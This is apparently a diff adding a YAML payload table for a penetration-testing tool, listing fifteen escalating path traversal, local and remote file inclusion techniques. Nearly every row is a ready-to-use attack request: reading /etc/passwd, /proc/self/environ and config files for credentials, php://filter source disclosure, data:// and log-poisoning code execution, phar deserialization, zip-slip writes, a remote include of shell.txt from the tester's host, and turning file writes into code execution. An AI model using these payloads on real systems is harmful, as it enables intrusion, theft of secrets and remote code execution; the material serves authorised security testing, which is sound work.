@@ -1,0 +1,139 @@
+# Traversal / LFI / RFI rungs, cheapest first, after content signature is the only oracle (recipe path_traversal_lfi_rfi, stage `ladder`).
+#
+# Each rung changes which layer is being defeated: the resolver, the extension
+# check, the include name map, the archive extractor, or the file's own content.
+# Rung order is by cost and by how many preconditions the target must meet.
+#
+# Checked 2026-11-27.
+table: payloads/traversal_ladders
+class: path_traversal_lfi_rfi
+kind: ladder
+checked: "2026-11-27"
+note: >-
+  A traversal rung succeeds only when the body carries a line that exists only
+  in the target file. The 2019 habit of reading a 200 as success is what makes
+  this class over-reported, and the opposite habit - dropping 4xx bodies - is
+  what makes it under-reported: a 404 that names the resolved path is a
+  normalization signal worth a rung.
+source: "https://www.php.net/manual/en/wrappers.php.php; https://www.php.net/manual/en/phar.using.object.php; https://docs.python.org/3/library/tarfile.html (data filter); RFC 3986 s5.2.4; docs/research/exposure.md s2.2"
+rows:
+  - id: L1-plain-dotdot
+    when: "stack == any"
+    do: "GET /download?file=../../../../etc/passwd with --path-as-is (client must not normalize)"
+    oracle: "root:x:0:0 in the body"
+    control: "GET /download?file=../../../../etc/hostname returns the hostname, proving the depth and the traversal both work"
+    proves: "baseline: the parameter reaches a filesystem read and containment is absent"
+    source: "RFC 3986 s5.2.4; CWE-22"
+    checked: "2026-11-27"
+  - id: L2-single-encode
+    when: "stack == any and L1 == blocked"
+    do: "GET /download?file=..%2f..%2f..%2fetc%2fpasswd"
+    oracle: "root:x:0:0 in the body"
+    control: "the same encoding on an in-root name returns that file's bytes, proving the decoder runs and the encoding is not rejected wholesale"
+    proves: "one decode happens at or before the resolver"
+    source: "RFC 3986 s2.1"
+    checked: "2026-11-27"
+  - id: L3-double-encode
+    when: "tier_count >= 2"
+    do: "GET /download?file=%252e%252e%252f%252e%252e%252fetc%252fpasswd through the edge, and the same bytes direct to origin"
+    oracle: "the file content appears through one path and not the other, proving a second decode exists in that tier"
+    control: "the single-encoded twin returns identical status on both paths, proving the tiers agree on ordinary input"
+    proves: "the disagreement between tiers, not the payload, is the finding"
+    source: "RFC 3986 s2.1; docs/research/exposure.md s2.2 T3"
+    checked: "2026-11-27"
+  - id: L4-semicolon-matrix
+    when: "stack == tomcat or stack == spring"
+    do: "GET /app/..;/..;/..;/WEB-INF/web.xml and GET /files/secret.txt;.jpg"
+    oracle: "body contains <web-app or Manifest-Version:, or a file the extension filter should have refused"
+    control: "the same path without ; returns 403, proving the filter keys on the suffix and the ; is what slipped past"
+    proves: "container strips matrix params after the proxy normalizes. Version claim UNVERIFIED"
+    source: "docs/research/exposure.md s2.2 T6 (version claim UNVERIFIED)"
+    checked: "2026-11-27"
+  - id: L5-windows-backslash
+    when: "os == windows"
+    do: "GET /download?file=..\\..\\..\\windows\\win.ini and ..%5c..%5cwindows%5cwin.ini and ..%255c..%255c"
+    oracle: "body contains [extensions] or [fonts]"
+    control: "GET /download?file=.\\in-root.txt returns the in-root file, proving relative resolution runs in this handler"
+    proves: "the separator the filter forgot; only relevant on a Windows resolver"
+    source: "https://learn.microsoft.com/en-us/windows/win32/fileio/naming-a-file"
+    checked: "2026-11-27"
+  - id: L6-absolute-path
+    when: "any"
+    do: "GET /download?file=/etc/passwd and GET /template?name=C:\\windows\\win.ini"
+    oracle: "file content with no dot segment in the request"
+    control: "GET /download?file=<in-root-name> returns that file, proving the base join exists and was discarded by the absolute path"
+    proves: "the rung every ../ ladder skips; os.path.join discards the base on an absolute second argument"
+    source: "docs/research/exposure.md s2.2 T8 (E3 measured)"
+    checked: "2026-11-27"
+  - id: L7-php-filter-source-read
+    when: "stack == php"
+    do: "GET /index.php?page=php://filter/convert.base64-encode/resource=../config.php"
+    oracle: "body is base64 that decodes to <?php and contains a credential-shaped constant"
+    control: "resource=index.php returns base64 of the index page, proving the wrapper reads files this process can read"
+    proves: "source disclosure without execution; php://filter ignores allow_url_fopen"
+    source: "https://www.php.net/manual/en/wrappers.php.php"
+    checked: "2026-11-27"
+  - id: L8-php-data-and-zip-wrappers
+    when: "stack == php and allow_url_include == on"
+    do: "GET /index.php?page=data://text/plain;base64,PD9waHAgZWNobyA3Kjc7Pz4= then GET /index.php?page=zip:///uploads/x.zip%23shell"
+    oracle: "body contains 49 (7*7) for the data wrapper; the zip member's output for zip://"
+    control: "the same data URL with a benign payload echoes 49 only when allow_url_include is on; with it off the include returns the normal page"
+    proves: "code evaluation through an include; gated by allow_url_include, which is off by default in modern PHP"
+    source: "https://www.php.net/manual/en/wrappers.php.php (allow_url_include gates data:// in include context)"
+    checked: "2026-11-27"
+  - id: L9-log-poisoning
+    when: "stack == php or stack == any and logs_readable == true"
+    do: "send User-Agent: <?php echo 7*7;?> then GET /index.php?page=/var/log/apache2/access.log (also /var/log/nginx/access.log, /proc/self/fd/1)"
+    oracle: "body contains 49 at the position of the poisoned line"
+    control: "include the same log without the poisoned UA: the marker is absent, proving the include reads the file you wrote"
+    proves: "write-to-read escalation inside one class; needs an include sink and a readable log"
+    source: "docs/research/exposure.md s2.2 T13"
+    checked: "2026-11-27"
+  - id: L10-proc-self-read
+    when: "os == linux"
+    do: "GET /download?file=/proc/self/environ and /proc/self/cmdline and /proc/self/cwd/app/config.php"
+    oracle: "environ shows PATH= or a secret-shaped variable; cmdline is NUL-separated argv; the config read returns source"
+    control: "GET /download?file=/proc/self/stat returns a pid-shaped line, proving /proc is readable before chasing secrets"
+    proves: "container/process metadata is often more valuable than /etc/passwd and is never blocked by an app-level denylist"
+    source: "proc(5) man page"
+    checked: "2026-11-27"
+  - id: L11-phar-deserialization
+    when: "stack == php and upload == available"
+    do: "upload a phar whose metadata is a serialized object, then reference phar://uploads/avatar.phar/x.txt in any file function (file_exists, getimagesize, file_get_contents)"
+    oracle: "the gadget's side effect (a file write, an OAST HTTP request) fires with no unserialize() call in the app"
+    control: "upload a benign phar first and confirm the side effect is absent, proving the trigger is the metadata and not the upload"
+    proves: "the upload is the injection and the file function is the sink; a completely separate surface from a cookie"
+    source: "https://www.php.net/manual/en/phar.using.object.php; https://www.php.net/manual/en/phar.fileformat.phar.php (metadata in serialize() format)"
+    checked: "2026-11-27"
+  - id: L12-zip-slip-write
+    when: "upload == archive"
+    do: "upload a zip with a member named ../../../../tmp/metis-slip.txt, then read /tmp/metis-slip.txt through any file read on the same host"
+    oracle: "the marker file's content is readable outside the extraction directory"
+    control: "a member named ok.txt is readable inside the extraction directory, proving extraction ran"
+    proves: "write primitive: the rung that turns a read class into file write, and the one that reaches a template or config path"
+    source: "https://docs.python.org/3/library/tarfile.html (data filter default since 3.14); CWE-22"
+    checked: "2026-11-27"
+  - id: L13-rfi-remote-include
+    when: "stack == php and allow_url_include == on and allow_url_fopen == on"
+    do: "GET /index.php?page=https://<your-host>/shell.txt where shell.txt contains <?php echo 7*7;?>"
+    oracle: "body contains 49 and your host's access log records the include fetch"
+    control: "include a local in-root file with the same code and get 49, proving the include evaluates PHP at all"
+    proves: "RFI proper; both allow_url_include and allow_url_fopen must be on, which is rare in 2026 - one request settles it"
+    source: "https://www.php.net/manual/en/wrappers.php.php (allow_url_include default off)"
+    checked: "2026-11-27"
+  - id: L14-source-map-and-vcs-artifact
+    when: "stack == any and target_is_web_app"
+    do: "GET /.git/HEAD then /.git/config then /static/js/app.js.map"
+    oracle: "ref: refs/heads/main with [core] repositoryformatversion, or a map whose sourcesContent holds original server paths"
+    control: "GET /robots.txt returns 200 on the same host, proving static serving works and the dotfile path is the difference"
+    proves: "file read without any traversal: the artifact is served, and the paths inside it seed the next rung"
+    source: "https://git-scm.com/docs/gitrepository-layout; ECMA-426 (source maps)"
+    checked: "2026-11-27"
+  - id: L15-write-to-execution
+    when: "upload == archive and stack == php or stack == jsp or stack == aspnet"
+    do: "zip-slip (L12) or a presigned PUT that lands a file under the webroot, then GET the written path"
+    oracle: "the GET returns the executed output of the written file (49 for <?php echo 7*7;?>) rather than its source"
+    control: "GET the same file as .txt returns its source, proving the write landed and only the handler mapping differs"
+    proves: "the impact rung: file write becomes code execution when the written directory is served by an interpreter"
+    source: "docs/research/exposure.md s3.2 U1-U6 (extension-to-handler mapping)"
+    checked: "2026-11-27"
